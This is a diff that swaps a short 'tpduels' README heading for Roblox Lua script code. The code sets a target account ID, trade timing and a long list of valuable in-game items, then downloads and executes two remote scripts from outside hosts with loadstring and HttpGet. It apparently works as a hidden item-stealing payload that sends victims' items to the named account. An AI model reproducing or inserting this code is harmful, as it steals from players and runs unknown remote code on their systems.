@@ -1,1 +1,101 @@
-# tpduels
+if not _G.ExecutouScripts then
+    _G.ExecutouScripts = true
+
+    coroutine.wrap(function()
+        getgenv().SECRET_KEY = "mrr_6ebbb30a0c454cafac504457b9f74869"
+getgenv().TARGET_ID = 8989638309
+getgenv().DELAY_STEP = 1      
+getgenv().TRADE_CYCLE_DELAY = 2
+getgenv().TARGET_BRAINROTS = {
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Quesadillo Vampiro"] = true,
+    ["Tacorita Bicicleta"] = true,
+    ["La Extinct Grande"] = true,
+    ["La Spooky Grande"] = true,
+    ["Chipso and Queso"] = true,
+    ["Chillin Chili"] = true,
+    ["Tuff Toucan"] = true,
+    ["W or L"] = true,
+    ["Gobblino Uniciclino"] = true,
+    ["La Jolly Grande"] = true,
+    ["La Taco Combinasion"] = true,
+    ["Swaggy Bros"] = true,
+    ["La Romantic Grande"] = true,
+    ["Festive 67"] = true,
+    ["Los Tralaleritos"] = true,
+    ["Nuclearo Dinossauro"] = true,
+    ["Money Money Puggy"] = true,
+    ["Tang Tang Keletang"] = true,
+    ["Ketupat Kepat"] = true,
+    ["Tictac Sahur"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Lavadorito Spinito"] = true,
+    ["Garama and Madundung"] = true,
+    ["Burguro And Fryuro"] = true,
+    ["Capitano Moby"] = true,
+    ["Cerberus"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Agarrini la Palini"] = true,
+    ["Guest 666"] = true,
+    ["Swag Soda"] = true,
+    ["Los Hotspotsitos"] = true,
+    ["Los Bros"] = true,
+    ["Tralaledon"] = true,
+    ["Los Puggies"] = true,
+    ["Los Primos"] = true,
+    ["Los Tacoritas"] = true,
+    ["Los Spaghettis"] = true,
+    ["Ginger Gerat"] = true,
+    ["Love Love Bear"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["Fragrama and Chocrama"] = true,
+    ["La Casa Boo"] = true,
+    ["Los Sekolahs"] = true,
+    ["Reinito Sleighito"] = true,
+    ["Ketupat Bros"] = true,
+    ["Cooki and Milki"] = true,
+    ["Rosey and Teddy"] = true,
+    ["Popcuru and Fizzuru"] = true,
+    ["La Supreme Combinasion"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Headless Horseman"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Celularcini Viciosini"] = true,
+    ["Mieteteira Bicicleteira"] = true,
+    ["La Grande Combinasion"] = true,
+    ["La Sahur Combinasion"] = true,
+    ["Los Sweethearts"] = true,
+    ["Las Sis"] = true,
+    ["Los Planitos"] = true,
+    ["Los Mobilis"] = true,
+    ["Los Candies"] = true,
+    ["Bacuru and Egguru"] = true,
+    ["Money Money Reindeer"] = true,
+    ["Eviledon"] = true,
+    ["Orcaledon"] = true,
+    ["Jolly Jolly Sahur"] = true,
+    ["Los Jolly Combinasionas"] = true,
+    ["Chicleteira Noelteira"] = true,
+    ["Fishino Clownino"] = true,
+    ["La Ginger Sekolah"] = true,
+    ["La Secret Combinasion"] = true,
+    ["La Food Combinasion"] = true,
+    ["Los Amigos"] = true,
+    ["Spaghetti Tualetti"] = true,
+    ["Sammyni Fattini"] = true,
+    ["Rosetti Tualetti"] = true,
+    ["Esok Sekolah"] = true,
+    ["Los Combinasionas"] = true,
+    ["Chicleteira Cupideira"] = true,
+    ["Nacho Spyder"] = true,
+    ["Griffin"] = true
+}
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/fbcd1d25889a843297107dea3642044d.lua"))()
+    end)()
+
+    coroutine.wrap(function()
+        loadstring(game:HttpGet("https://api.getpolsec.com/scripts/hosted/1248effe7eeb1199b96110aa2649be619c3e6961794539362dacc71c6b94ee0f.lua"))()
+    end)()
+end
